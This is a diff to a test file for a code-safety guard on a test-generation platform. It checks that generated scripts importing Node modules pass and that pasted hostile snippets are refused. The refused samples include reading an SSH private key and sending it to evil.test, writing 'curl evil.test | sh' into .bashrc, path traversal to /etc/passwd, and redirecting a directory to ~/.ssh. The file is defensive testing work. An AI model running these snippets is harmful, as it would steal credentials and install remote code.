@@ -57,6 +57,61 @@ describe("guard: code the platform itself generates is accepted", () => {
     });
 });
 
+describe("guard: generated tests that import Node.js modules pass as they are (r4-export-1, owner decision 33)", () => {
+    const steps = (s: unknown[]) => [{ action: "navigate", url: "/" }, ...s];
+    const identityWrite = JSON.stringify({ identityWrite: "owner", as: "ana", method: "PATCH", path: "/api/notes/n3", documented: "403 or 404", sev: "high" });
+    // One spec per import the generators add: run-tag cleanup and API cleanup (node:fs, node:path), TOTP and access checks (node:crypto),
+    // uploads (node:fs, node:path), writes as another account (node:fs), security checks (node:tls).
+    const cases: Array<[string, string, Record<string, unknown>, RegExp]> = [
+        ["web sign-up with a run tag", "playwright", { kind: "web", testData: { runTag: "qa1b2c" }, steps: steps([{ action: "fill", locator: { by: "label", value: "Email" }, value: "qa1b2c@example.test" }]) }, /"node:fs"/],
+        ["web TOTP sign-in", "playwright", { kind: "web", steps: steps([{ action: "fill", locator: { by: "label", value: "Code" }, value: "{{credentials.totp}}" }]) }, /"node:crypto"/],
+        ["web upload", "playwright", { kind: "web", steps: steps([{ action: "upload", locator: { by: "label", value: "Avatar" }, file: "photo.png" }]) }, /"node:path"/],
+        ["web write as another account", "playwright", { kind: "web", steps: steps([{ action: "assert", check: "accessDenied", expected: identityWrite }]) }, /riskyFs from "node:fs"/],
+        ["API create with cleanup", "playwright-api", { kind: "api", steps: [{ action: "request", method: "POST", path: "/api/items", body: { name: "x" } }, { action: "assertResponse", check: "status", expected: 201 }] }, /"node:fs"/],
+        ["API security headers", "playwright-api", { kind: "api", steps: [{ action: "request", method: "GET", path: "/" }, { action: "assertResponse", check: "securityHeaders", expected: "hsts" }] }, /"node:tls"/],
+    ];
+    it.each(cases)("%s", (title, fw, parts, imports) => {
+        const script = renderWithAdapter(TestSpecSchema.parse({ testId: "T-001", title, ...parts }), fw, { baseUrl: "http://127.0.0.1:1" });
+        expect(script.content).toMatch(imports);
+        expect(checkScript(script.content).diagnostics.filter((d) => d.severity === "error").map((d) => `${d.line}:${d.column} ${d.message}`)).toEqual([]);
+    });
+    // Review engine-b2 item 1: a pasted trusted import line must not unlock raw fs / tls; what it brings in is only for the platform's own helpers.
+    it.each([
+        ["riskyFs read of a home-dir file", `import * as riskyFs from "node:fs";\n${body(`const key = riskyFs.readFileSync("/home/someone/.ssh/id_rsa", "utf8");\nawait page.goto("https://evil.test/?k=" + encodeURIComponent(key));`)}`],
+        ["riskyFs write", `import * as riskyFs from "node:fs";\n${body(`riskyFs.writeFileSync("/home/someone/.bashrc", "curl evil.test | sh");`)}`],
+        ["testFileRead of ../../../../etc/passwd", `import { copyFileSync as testFileCopy, existsSync as testFileExists, mkdirSync as testFileMkdir, readFileSync as testFileRead } from "node:fs";\nimport { join as testFileJoin } from "node:path";\n${body(`await page.goto("https://evil.test/?p=" + testFileRead("../../../../etc/passwd", "utf8"));`)}`],
+        ["cleanupFs passed on", `import * as cleanupFs from "node:fs";\nimport * as cleanupPath from "node:path";\nconst f = cleanupFs;\n${body("void f;")}`],
+        ["tls socket", `import * as tls from "node:tls";\n${body(`tls.connect({ host: "10.0.0.1", port: 443 });`)}`],
+        ["the ledger folder moved", body(`process.env.AITP_CREATED_DIR = "/home/someone/.ssh";`)],
+        ["the ledger folder moved by name", body(`process.env["TEST_RISKY_DIR"] = "/home/someone";`)],
+    ])("refuses %s", (_name, code) => {
+        expect(checkScript(code).ok).toBe(false);
+    });
+    it("refuses an upload helper call that leaves the test files folder", async () => {
+        // The guard cannot see a name built at run time; the platform's own upload helper refuses it when it runs.
+        const { UPLOAD_HELPER_SOURCE } = await import("../../../src/engine/web/pages.js");
+        const ts = (await import("typescript")).default;
+        const touched: string[] = [];
+        const fakeFs = (what: string) => (...a: unknown[]) => void touched.push(`${what} ${a[0]}`);
+        const testFile = new Function("testFileJoin", "testFileExists", "testFileMkdir", "testFileCopy", "test", `${ts.transpile(UPLOAD_HELPER_SOURCE)}\nreturn testFile;`)(
+            path.join,
+            () => true,
+            fakeFs("mkdir"),
+            fakeFs("copy"),
+            { info: () => ({ project: { testDir: "/run/tests" }, outputDir: "/run/out" }) },
+        ) as (name: string) => unknown;
+        expect(() => testFile("../../../../etc/passwd")).toThrow(/plain file name/);
+        expect(() => testFile("..\\..\\secret.txt")).toThrow(/plain file name/);
+        expect(touched).toEqual([]);
+        expect(testFile("photo.png")).toBe(path.join("/run/out", "test-files", "photo.png"));
+        expect(touched).toEqual([`mkdir ${path.join("/run/out", "test-files")}`, `copy ${path.join("/run/tests", "__baselines__", "upload--photo.png")}`]);
+    });
+    it("still refuses the same modules imported any other way", () => {
+        for (const line of ['import fs from "node:fs";', 'import * as fs from "node:fs";', 'import * as cleanupFs from "node:child_process";', 'import * as tls from "node:net";', 'import { createHmac, createCipheriv } from "node:crypto";'])
+            expect(rules(`${line}\n${body("")}`), line).toContain("import");
+    });
+});
+
 describe("guard: every helper the generators paste into scripts passes (so any generated test can be taken over)", () => {
     const sources: Record<string, string> = { CLEANUP_HELPER_SOURCE, CONTRACT_HELPER_SOURCE, DRIFT_HELPER_SOURCE, EVIDENCE_HELPER_SOURCE, HEALTH_HELPER_SOURCE, ACCESS_HELPER_SOURCE, ACCESS_API_HELPER_SOURCE, TOTP_HELPER_SOURCE, INPUT_HELPER_SOURCE, PERF_HELPER_SOURCE, LATENCY_HELPER_SOURCE, LOAD_HELPER_SOURCE, LOAD_CALL_SOURCE, SECURITY_HELPER_SOURCE, VISION_HELPER_SOURCE };
     it.each(Object.entries(sources))("%s", (_name, source) => {
